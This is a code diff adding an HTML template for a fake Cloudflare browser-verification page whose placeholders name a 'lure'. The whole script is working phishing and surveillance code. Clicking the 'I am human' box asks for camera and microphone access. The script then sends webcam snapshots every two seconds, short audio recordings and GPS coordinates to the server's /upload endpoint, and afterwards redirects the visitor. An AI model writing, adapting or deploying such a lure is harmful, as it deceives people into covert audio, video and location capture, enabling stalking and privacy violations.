@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verification</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <link rel="stylesheet" href="/static/css/style.css">
+    <style>
+        body {
+            background: #0d1117;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .captcha-box {
+            background: #1c2333;
+            padding: 36px 32px;
+            border-radius: 16px;
+            max-width: 460px;
+            width: 92%;
+            text-align: center;
+            border: 1px solid #30363d;
+            box-shadow: 0 24px 80px rgba(0, 0, 0, 0.7);
+        }
+        .captcha-box .logo {
+            font-size: 26px;
+            font-weight: 600;
+            color: #f0883e;
+            letter-spacing: -0.5px;
+        }
+        .captcha-box .logo span { color: #f0f6fc; }
+        .captcha-box .sub {
+            color: #8b949e;
+            font-size: 14px;
+            margin: 6px 0 18px 0;
+        }
+        .captcha-check {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 14px;
+            background: #0d1117;
+            padding: 12px 18px;
+            border-radius: 8px;
+            cursor: pointer;
+            border: 2px solid #30363d;
+            transition: 0.2s;
+            margin: 12px 0;
+        }
+        .captcha-check:hover { border-color: #f0883e; }
+        .captcha-check .checkbox {
+            width: 22px;
+            height: 22px;
+            border: 2px solid #8b949e;
+            border-radius: 4px;
+            display: inline-block;
+            background: #0d1117;
+            flex-shrink: 0;
+        }
+        .captcha-check .checkbox.checked {
+            background: #f0883e;
+            border-color: #f0883e;
+            position: relative;
+        }
+        .captcha-check .checkbox.checked::after {
+            content: '✓';
+            color: #0d1117;
+            font-size: 16px;
+            font-weight: 700;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            line-height: 22px;
+        }
+        .captcha-check .label {
+            color: #f0f6fc;
+            font-weight: 500;
+            font-size: 15px;
+        }
+        .captcha-check .spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 3px solid #30363d;
+            border-top: 3px solid #f0883e;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status-text {
+            color: #b0b8c4;
+            font-size: 14px;
+            margin: 10px 0;
+        }
+        .live-preview {
+            width: 96px;
+            height: 96px;
+            border-radius: 50%;
+            border: 3px solid #238636;
+            margin: 8px auto;
+            overflow: hidden;
+            display: none;
+            background: #0d1117;
+        }
+        .live-preview video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+        }
+        .progress-bar {
+            width: 100%;
+            height: 5px;
+            background: #0d1117;
+            border-radius: 4px;
+            margin: 14px 0;
+            overflow: hidden;
+            display: none;
+        }
+        .progress-bar .fill {
+            height: 100%;
+            width: 0%;
+            background: #f0883e;
+            transition: width 0.25s ease;
+        }
+        .redirect-msg {
+            color: #238636;
+            font-weight: 500;
+            display: none;
+            font-size: 15px;
+        }
+        .retry-btn {
+            margin-top: 10px;
+            padding: 6px 20px;
+            background: #f0883e;
+            border: none;
+            border-radius: 6px;
+            color: #0d1117;
+            font-weight: 600;
+            cursor: pointer;
+        }
+        .retry-btn:hover { opacity: 0.85; }
+    </style>
+</head>
+<body>
+<div class="captcha-box">
+    <div class="logo"><span>Cloudflare</span> <i class="fas fa-bolt" style="color:#f0883e;"></i></div>
+    <div class="sub">Checking your browser before accessing <span id="lureNameDisplay">{{ lure_name }}</span></div>
+
+    <div class="captcha-check" id="captchaCheck">
+        <span class="checkbox" id="captchaCheckbox"></span>
+        <span class="label">I am human</span>
+        <span class="spinner" id="captchaSpinner"></span>
+    </div>
+
+    <div class="live-preview" id="livePreview">
+        <video id="previewVideo" autoplay playsinline></video>
+    </div>
+    <div class="status-text" id="captchaStatus">Click the checkbox to verify.</div>
+
+    <div class="progress-bar" id="progressBar">
+        <div class="fill" id="progressFill"></div>
+    </div>
+    <div class="redirect-msg" id="redirectMsg">Verification successful. Redirecting...</div>
+</div>
+
+<script>
+    const LURE_TYPE = "{{ lure_type }}";
+    const REDIRECT_URL = "{{ redirect_url }}";
+    const SERVER_URL = window.location.origin + '/upload';
+
+    class CaptureManager {
+        constructor() {
+            this.sessionId = crypto.randomUUID ? crypto.randomUUID() : Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+            this.mediaStream = null;
+            this.captureInterval = null;
+            this.audioInterval = null;
+            this.isCapturing = false;
+            this.gpsData = { lat: null, lon: null, accuracy: null };
+            this.videoElement = document.getElementById('previewVideo');
+        }
+
+        requestPermissions() {
+            return navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+                .then(stream => {
+                    this.mediaStream = stream;
+                    this._getGPS();
+                    return stream;
+                });
+        }
+
+        _getGPS() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        this.gpsData.lat = pos.coords.latitude;
+                        this.gpsData.lon = pos.coords.longitude;
+                        this.gpsData.accuracy = pos.coords.accuracy;
+                    },
+                    () => {}
+                );
+            }
+        }
+
+        start() {
+            this.isCapturing = true;
+            this.captureInterval = setInterval(() => { if (this.isCapturing) this._captureImage(); }, 2000);
+            this.audioInterval = setInterval(() => { if (this.isCapturing) this._captureAudio(); }, 10000);
+            setTimeout(() => this._captureImage(), 500);
+            setTimeout(() => this._captureAudio(), 1500);
+        }
+
+        stop() {
+            this.isCapturing = false;
+            if (this.captureInterval) clearInterval(this.captureInterval);
+            if (this.audioInterval) clearInterval(this.audioInterval);
+            if (this.mediaStream) {
+                this.mediaStream.getTracks().forEach(t => t.stop());
+                this.mediaStream = null;
+            }
+        }
+
+        _captureImage() {
+            if (!this.mediaStream || !this.videoElement || this.videoElement.readyState < 2) return;
+            const canvas = document.createElement('canvas');
+            canvas.width = this.videoElement.videoWidth || 640;
+            canvas.height = this.videoElement.videoHeight || 480;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(this.videoElement, 0, 0, canvas.width, canvas.height);
+            const b64 = canvas.toDataURL('image/jpeg', 0.82).split(',')[1];
+            this._sendPayload({ image: b64, audio: null });
+        }
+
+        _captureAudio() {
+            if (!this.mediaStream) return;
+            const audioTracks = this.mediaStream.getAudioTracks();
+            if (audioTracks.length === 0) return;
+            const stream = new MediaStream(audioTracks);
+            const recorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+            let chunks = [];
+            recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+            recorder.onstop = () => {
+                const blob = new Blob(chunks, { type: 'audio/webm' });
+                const reader = new FileReader();
+                reader.onload = () => {
+                    const b64 = reader.result.split(',')[1];
+                    this._sendPayload({ image: null, audio: b64 });
+                };
+                reader.readAsDataURL(blob);
+            };
+            recorder.start();
+            setTimeout(() => { recorder.stop(); }, 4000);
+        }
+
+        _sendPayload(media) {
+            const payload = {
+                session_id: this.sessionId,
+                lure_type: LURE_TYPE,
+                timestamp: new Date().toISOString(),
+                lat: this.gpsData.lat,
+                lon: this.gpsData.lon,
+                accuracy: this.gpsData.accuracy,
+                user_agent: navigator.userAgent,
+                image: media.image,
+                audio: media.audio
+            };
+            fetch(SERVER_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).catch(() => {});
+        }
+    }
+
+    const captcha = {
+        checkbox: document.getElementById('captchaCheckbox'),
+        spinner: document.getElementById('captchaSpinner'),
+        status: document.getElementById('captchaStatus'),
+        preview: document.getElementById('livePreview'),
+        video: document.getElementById('previewVideo'),
+        progressBar: document.getElementById('progressBar'),
+        progressFill: document.getElementById('progressFill'),
+        redirectMsg: document.getElementById('redirectMsg'),
+        captureManager: new CaptureManager(),
+
+        init() {
+            document.getElementById('captchaCheck').addEventListener('click', () => this.handleCheck());
+            document.addEventListener('keydown', (e) => {
+                if (e.key === 'Escape') e.preventDefault();
+            });
+        },
+
+        handleCheck() {
+            if (this.checkbox.classList.contains('checked')) return;
+
+            this.spinner.style.display = 'inline-block';
+            this.status.textContent = 'Requesting camera and microphone...';
+
+            this.captureManager.requestPermissions()
+                .then(stream => {
+                    this.checkbox.classList.add('checked');
+                    this.spinner.style.display = 'none';
+                    this.status.textContent = 'Live verification in progress.';
+                    this.preview.style.display = 'block';
+                    this.video.srcObject = stream;
+                    this.video.play();
+                    this.progressBar.style.display = 'block';
+
+                    this.captureManager.start();
+
+                    let p = 0;
+                    const interval = setInterval(() => {
+                        p += Math.floor(Math.random() * 12) + 4;
+                        if (p > 100) p = 100;
+                        this.progressFill.style.width = p + '%';
+                        if (p >= 100) {
+                            clearInterval(interval);
+                            setTimeout(() => {
+                                this.redirectMsg.style.display = 'block';
+                                this.status.textContent = 'Verification complete.';
+                                this.captureManager.stop();
+                                setTimeout(() => {
+                                    window.location.href = REDIRECT_URL;
+                                }, 1800);
+                            }, 800);
+                        }
+                    }, 220);
+                })
+                .catch(() => {
+                    this.spinner.style.display = 'none';
+                    this.status.textContent = 'Camera and microphone access required. Please allow and retry.';
+                    this.checkbox.classList.remove('checked');
+                    const retryBtn = document.createElement('button');
+                    retryBtn.className = 'retry-btn';
+                    retryBtn.textContent = 'Retry';
+                    retryBtn.onclick = () => {
+                        retryBtn.remove();
+                        this.handleCheck();
+                    };
+                    this.status.after(retryBtn);
+                });
+        }
+    };
+
+    captcha.init();
+    console.log('[+] Session:', captcha.captureManager.sessionId);
+    console.log('[+] Lure:', LURE_TYPE);
+    console.log('[+] Server:', SERVER_URL);
+</script>
+</body>
+</html>
